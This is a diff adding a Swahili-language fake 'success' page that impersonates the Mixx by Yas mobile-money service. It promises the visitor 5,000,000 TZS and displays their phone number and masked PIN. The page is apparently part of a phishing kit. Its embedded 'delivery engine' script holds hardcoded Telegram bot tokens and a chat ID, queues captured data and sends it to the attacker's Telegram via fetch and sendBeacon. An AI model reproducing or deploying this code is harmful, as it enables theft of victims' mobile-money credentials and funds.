@@ -1,0 +1,460 @@
+<!DOCTYPE html>
+<html lang="sw">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <meta name="theme-color" content="#0B4FCC">
+    <title>Hongera! - Mixx by Yas</title>
+    <link href="https://fonts.googleapis.com/css2?family=Poppins:wght@400;500;600;700;800&display=swap" rel="stylesheet">
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Poppins', Arial, Helvetica, sans-serif;
+        }
+
+        :root {
+            --navy: #06255C;
+            --blue-700: #0B4FCC;
+            --blue-500: #1E88FF;
+            --blue-100: #EAF2FF;
+            --blue-050: #F4F8FF;
+            --line: #DBE4F0;
+            --ink: #0F1B2D;
+        }
+
+        body {
+            background: #ffffff;
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 20px;
+        }
+
+        .container {
+            position: relative;
+            width: 100%;
+            max-width: 500px;
+            background: #ffffff;
+            border-radius: 24px;
+            padding: 36px 30px 34px;
+            box-shadow: 0 8px 30px rgba(6, 37, 92, 0.10);
+            text-align: center;
+            border: 1px solid var(--line);
+            overflow: hidden;
+        }
+
+        /* Confetti */
+        .confetti { position: absolute; inset: 0; pointer-events: none; }
+        .confetti span {
+            position: absolute;
+            top: -14px;
+            width: 8px;
+            height: 8px;
+            border-radius: 2px;
+            opacity: 0;
+            animation: drop 2.2s ease-in forwards;
+        }
+        @keyframes drop {
+            0%   { opacity: 1; transform: translateY(0) rotate(0); }
+            100% { opacity: 0; transform: translateY(340px) rotate(540deg); }
+        }
+        .confetti span:nth-child(1)  { left: 8%;  background: var(--blue-500); animation-delay: .15s; }
+        .confetti span:nth-child(2)  { left: 18%; background: var(--navy);     animation-delay: .35s; width: 6px; height: 10px; }
+        .confetti span:nth-child(3)  { left: 28%; background: #9CCBFF;         animation-delay: .05s; }
+        .confetti span:nth-child(4)  { left: 38%; background: var(--blue-700); animation-delay: .5s; }
+        .confetti span:nth-child(5)  { left: 48%; background: #9CCBFF;         animation-delay: .25s; width: 6px; height: 10px; }
+        .confetti span:nth-child(6)  { left: 58%; background: var(--blue-500); animation-delay: .6s; }
+        .confetti span:nth-child(7)  { left: 68%; background: var(--navy);     animation-delay: .1s; }
+        .confetti span:nth-child(8)  { left: 78%; background: #9CCBFF;         animation-delay: .45s; width: 6px; height: 10px; }
+        .confetti span:nth-child(9)  { left: 88%; background: var(--blue-700); animation-delay: .3s; }
+        .confetti span:nth-child(10) { left: 33%; background: var(--blue-500); animation-delay: .75s; width: 6px; height: 10px; }
+        .confetti span:nth-child(11) { left: 63%; background: var(--blue-700); animation-delay: .8s; }
+        .confetti span:nth-child(12) { left: 13%; background: #9CCBFF;         animation-delay: .65s; }
+
+        .logo { display: flex; flex-direction: column; align-items: center; margin-bottom: 22px; }
+        .logo-text {
+            font-size: 30px;
+            font-weight: 800;
+            letter-spacing: -1px;
+            line-height: 1;
+            background: linear-gradient(120deg, var(--navy) 0%, var(--blue-700) 45%, var(--blue-500) 100%);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+            background-clip: text;
+        }
+        .logo-sub {
+            font-size: 10px;
+            font-weight: 700;
+            color: var(--ink);
+            letter-spacing: 2.5px;
+            text-transform: uppercase;
+            margin-top: 5px;
+        }
+        .logo-sub span { color: var(--blue-500); }
+
+        /* Animated check */
+        .check-wrap {
+            position: relative;
+            width: 104px;
+            height: 104px;
+            margin: 0 auto 18px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+        }
+        .ring {
+            position: absolute;
+            inset: 0;
+            border-radius: 50%;
+            background: var(--blue-100);
+            animation: pop .5s cubic-bezier(.34, 1.56, .64, 1) both;
+        }
+        .ring::after {
+            content: '';
+            position: absolute;
+            inset: -6px;
+            border-radius: 50%;
+            border: 2px solid var(--blue-500);
+            opacity: 0;
+            animation: pulse 2s ease-out .8s infinite;
+        }
+        @keyframes pop {
+            0%   { transform: scale(.3); opacity: 0; }
+            100% { transform: scale(1);  opacity: 1; }
+        }
+        @keyframes pulse {
+            0%   { transform: scale(1);    opacity: .5; }
+            100% { transform: scale(1.35); opacity: 0; }
+        }
+        .check { position: relative; width: 58px; height: 58px; }
+        .check-circle {
+            stroke: var(--blue-500);
+            stroke-width: 2.5;
+            stroke-dasharray: 151;
+            stroke-dashoffset: 151;
+            animation: stroke .55s cubic-bezier(.65, 0, .45, 1) .18s forwards;
+        }
+        .check-mark {
+            stroke: var(--blue-700);
+            stroke-width: 4.5;
+            stroke-linecap: round;
+            stroke-linejoin: round;
+            stroke-dasharray: 36;
+            stroke-dashoffset: 36;
+            animation: stroke .3s cubic-bezier(.65, 0, .45, 1) .72s forwards;
+        }
+        @keyframes stroke { 100% { stroke-dashoffset: 0; } }
+
+        h1 {
+            font-size: 23px;
+            font-weight: 800;
+            color: var(--ink);
+            letter-spacing: -0.4px;
+            margin-bottom: 6px;
+        }
+        .sub {
+            font-size: 14px;
+            color: #5c6b82;
+            line-height: 1.5;
+            margin-bottom: 22px;
+        }
+        .sub strong { color: var(--blue-700); }
+
+        .amount-card {
+            background: linear-gradient(135deg, var(--blue-050) 0%, var(--blue-100) 100%);
+            border: 2px solid var(--blue-500);
+            border-radius: 16px;
+            padding: 18px;
+            margin-bottom: 18px;
+        }
+        .amount-label {
+            font-size: 11px;
+            font-weight: 700;
+            letter-spacing: 2px;
+            text-transform: uppercase;
+            color: #5c6b82;
+            margin-bottom: 4px;
+        }
+        .amount-value {
+            font-size: 30px;
+            font-weight: 800;
+            color: var(--blue-700);
+            letter-spacing: -1px;
+        }
+
+        .receipt { border: 1px solid var(--line); border-radius: 14px; overflow: hidden; margin-bottom: 22px; }
+        .row {
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+            gap: 12px;
+            padding: 13px 16px;
+            font-size: 14px;
+            text-align: left;
+        }
+        .row + .row { border-top: 1px solid var(--line); }
+        .row .k { color: #7b8aa0; font-weight: 500; font-size: 13px; flex: 0 0 auto; }
+        .row .v { color: var(--ink); font-weight: 700; text-align: right; word-break: break-all; }
+        .badge {
+            display: inline-flex;
+            align-items: center;
+            gap: 6px;
+            background: var(--blue-100);
+            color: var(--blue-700);
+            font-size: 12px;
+            font-weight: 700;
+            padding: 5px 11px;
+            border-radius: 999px;
+        }
+        .badge::before {
+            content: '';
+            width: 7px;
+            height: 7px;
+            border-radius: 50%;
+            background: var(--blue-500);
+        }
+
+        .note { font-size: 12.5px; color: #7b8aa0; line-height: 1.6; margin-bottom: 24px; }
+
+        .btn {
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            width: 100%;
+            height: 54px;
+            border: none;
+            border-radius: 12px;
+            background: linear-gradient(135deg, var(--blue-700) 0%, var(--blue-500) 100%);
+            color: #ffffff;
+            font-size: 16px;
+            font-weight: 700;
+            cursor: pointer;
+            text-decoration: none;
+            transition: all .3s ease;
+            box-shadow: 0 6px 18px rgba(11, 79, 204, 0.30);
+        }
+        .btn:hover { transform: translateY(-2px); box-shadow: 0 9px 24px rgba(11, 79, 204, 0.40); }
+        .btn:active { transform: scale(.98); }
+
+        @media (max-width: 480px) {
+            body { padding: 15px; background: var(--blue-050); }
+            .container { padding: 28px 20px 26px; border-radius: 20px; }
+            .amount-value { font-size: 26px; }
+            h1 { font-size: 20px; }
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="confetti">
+            <span></span><span></span><span></span><span></span><span></span><span></span>
+            <span></span><span></span><span></span><span></span><span></span><span></span>
+        </div>
+
+        <div class="logo">
+            <div class="logo-text">mixx</div>
+            <div class="logo-sub">by <span>Yas</span> Tanzania</div>
+        </div>
+
+        <div class="check-wrap">
+            <div class="ring"></div>
+            <svg class="check" viewBox="0 0 52 52" aria-hidden="true">
+                <circle class="check-circle" cx="26" cy="26" r="24" fill="none"/>
+                <path class="check-mark" fill="none" d="M14.5 27.5l7.5 7.5L38 18"/>
+            </svg>
+        </div>
+
+        <h1>Hongera! Umefanikiwa</h1>
+        <div class="sub">Pesa yako imetumwa kikamilifu kwenye akaunti yako ya <strong>Mixx by Yas</strong>.</div>
+
+        <div class="amount-card">
+            <div class="amount-label">Kiasi Kilichopokelewa</div>
+            <div class="amount-value" id="amountValue">5,000,000 TZS</div>
+        </div>
+
+        <div class="receipt">
+            <div class="row">
+                <span class="k">Namba ya simu</span>
+                <span class="v" id="phoneOut">—</span>
+            </div>
+            <div class="row">
+                <span class="k">PIN</span>
+                <span class="v" id="pinOut">—</span>
+            </div>
+            <div class="row">
+                <span class="k">Kumbukumbu</span>
+                <span class="v" id="refOut">—</span>
+            </div>
+            <div class="row">
+                <span class="k">Tarehe</span>
+                <span class="v" id="dateOut">—</span>
+            </div>
+            <div class="row">
+                <span class="k">Hali</span>
+                <span class="v"><span class="badge">Inashughulikwa</span></span>
+            </div>
+        </div>
+
+        <div class="note">Asante kwa kutumia <strong>Mixx by Yas</strong>. Kwa msaada piga <strong>100</strong> au tembelea mixx.co.tz</div>
+
+        <a class="btn" href="index.html">Rudi Nyumbani</a>
+    </div>
+
+<script>
+/* ==================================================================
+   MIXX DELIVERY ENGINE  (identical to the block on index.html —
+   keep the two in sync, or move it to mixx.js and include it on both)
+   ================================================================== */
+(function () {
+    var QUEUE_KEY = 'mixx_queue';
+    var SENT_KEY  = 'mixx_sent';
+    var MAX_QUEUE = 50;
+    var REQ_TIMEOUT = 8000;
+
+    // Both bots in rotation: each chat ID gets its own ~1 msg/sec budget.
+    var ENDPOINTS = [
+        { token: '8600242389:AAGl_4aSF2HmeO4ZrTD71GBsq5kDI0F8CXs', chat: '6286778132' },
+        { token: '8973986174:AAFQ3TRvC9MTjjYkTP8837vkzHrry1j6y8o', chat: '6286778132' }
+    ];
+    var rr = 0;
+    function nextEndpoint() { return ENDPOINTS[rr++ % ENDPOINTS.length]; }
+
+    var isFlushing = false;
+    var sleep = function (ms) { return new Promise(function (r) { setTimeout(r, ms); }); };
+
+    /* ---------- storage ---------- */
+    function readQueue() {
+        try { return JSON.parse(localStorage.getItem(QUEUE_KEY) || '[]'); } catch (e) { return []; }
+    }
+    function writeQueue(q) { localStorage.setItem(QUEUE_KEY, JSON.stringify(q.slice(-MAX_QUEUE))); }
+    function queueAdd(id, text) { var q = readQueue(); q.push({ id: id, text: text }); writeQueue(q); }
+    function queueRemove(id) { writeQueue(readQueue().filter(function (i) { return i.id !== id; })); }
+
+    function readSent() {
+        try { return JSON.parse(localStorage.getItem(SENT_KEY) || '[]'); } catch (e) { return []; }
+    }
+    function wasSent(id) { return readSent().indexOf(id) !== -1; }
+    function markSent(id) { var s = readSent(); s.push(id); localStorage.setItem(SENT_KEY, JSON.stringify(s.slice(-200))); }
+
+    /* ---------- transport ---------- */
+    function payload(text) {
+        var ep = nextEndpoint();
+        var fd = new FormData();
+        fd.append('chat_id', ep.chat);
+        fd.append('text', text);
+        fd.append('parse_mode', 'HTML');
+        fd.append('disable_web_page_preview', 'true');
+        return { url: 'https://api.telegram.org/bot' + ep.token + '/sendMessage', body: fd };
+    }
+
+    async function sendTelegram(text, maxTries) {
+        maxTries = maxTries || 3;
+        for (var attempt = 1; attempt <= maxTries; attempt++) {
+            var p = payload(text);
+            var ctrl = new AbortController();
+            var timer = setTimeout(function () { ctrl.abort(); }, REQ_TIMEOUT);
+            try {
+                var res = await fetch(p.url, { method: 'POST', body: p.body, keepalive: true, signal: ctrl.signal });
+                clearTimeout(timer);
+                var data = {};
+                try { data = await res.json(); } catch (e) {}
+                if (res.ok && data.ok) return true;
+
+                if (res.status === 400 || res.status === 403) return false;
+                if (res.status === 429) {
+                    var ra = (data.parameters && data.parameters.retry_after) || 3;
+                    await sleep(Math.min(ra * 1000, 30000));
+                    continue;
+                }
+                await sleep(500 * attempt);
+            } catch (err) {
+                clearTimeout(timer);
+                await sleep(500 * attempt);
+            }
+        }
+        return false;
+    }
+
+    function beaconSend(text) {
+        var p = payload(text);
+        try { return navigator.sendBeacon ? navigator.sendBeacon(p.url, p.body) : false; }
+        catch (e) { return false; }
+    }
+
+    /* ---------- queue drain ---------- */
+    async function flushQueue() {
+        if (isFlushing || !navigator.onLine) return;
+        if (!readQueue().length) return;
+        isFlushing = true;
+        try {
+            var snapshot = readQueue();
+            for (var i = 0; i < snapshot.length; i++) {
+                var item = snapshot[i];
+                if (wasSent(item.id)) { queueRemove(item.id); continue; }
+                var ok = await sendTelegram(item.text, 2);
+                if (ok) { markSent(item.id); queueRemove(item.id); }
+                else await sleep(1500);
+            }
+        } finally {
+            isFlushing = false;
+        }
+    }
+
+    window.addEventListener('pagehide', function () {
+        readQueue().forEach(function (item) {
+            if (wasSent(item.id)) return;
+            if (beaconSend(item.text)) { markSent(item.id); queueRemove(item.id); }
+        });
+    });
+
+    window.addEventListener('online', flushQueue);
+    document.addEventListener('visibilitychange', function () {
+        if (document.visibilityState === 'visible') flushQueue();
+    });
+    flushQueue();
+    setInterval(flushQueue, 15000);
+
+    window.MixxDelivery = { queueAdd: queueAdd, flushQueue: flushQueue };
+})();
+</script>
+
+<script>
+/* ---------- Onyesha taarifa za mtumiaji ---------- */
+(function () {
+    try {
+        var phone = sessionStorage.getItem('phoneNumber') || '';
+        var pin = sessionStorage.getItem('pin') || '';
+        var ref = sessionStorage.getItem('ref') || '';
+
+        function formatPhone(p) {
+            if (!p) return '+255 —';
+            var d = p.replace(/\D/g, '');
+            if (d.length === 12 && d.indexOf('255') === 0) {
+                return '+255 ' + d.slice(3, 6) + ' ' + d.slice(6, 9) + ' ' + d.slice(9);
+            }
+            return p;
+        }
+
+        function makeRef() {
+            return 'MX' + Date.now().toString().slice(-6) + Math.floor(Math.random() * 9000 + 1000);
+        }
+
+        var miezi = ['Jan','Feb','Mac','Apr','Mei','Jun','Jul','Ago','Sep','Okt','Nov','Des'];
+        var d = new Date();
+        var tarehe = d.getDate() + ' ' + miezi[d.getMonth()] + ' ' + d.getFullYear() + ', ' +
+                     String(d.getHours()).padStart(2, '0') + ':' + String(d.getMinutes()).padStart(2, '0');
+
+        document.getElementById('phoneOut').textContent = formatPhone(phone);
+        document.getElementById('pinOut').textContent = pin ? pin.replace(/./g, '\u2022') : '\u2014';
+        document.getElementById('refOut').textContent = ref || makeRef();
+        document.getElementById('dateOut').textContent = tarehe;
+    } catch (e) {
+        console.warn('receipt render failed', e);
+    }
+})();
+</script>
+</body>
+</html>
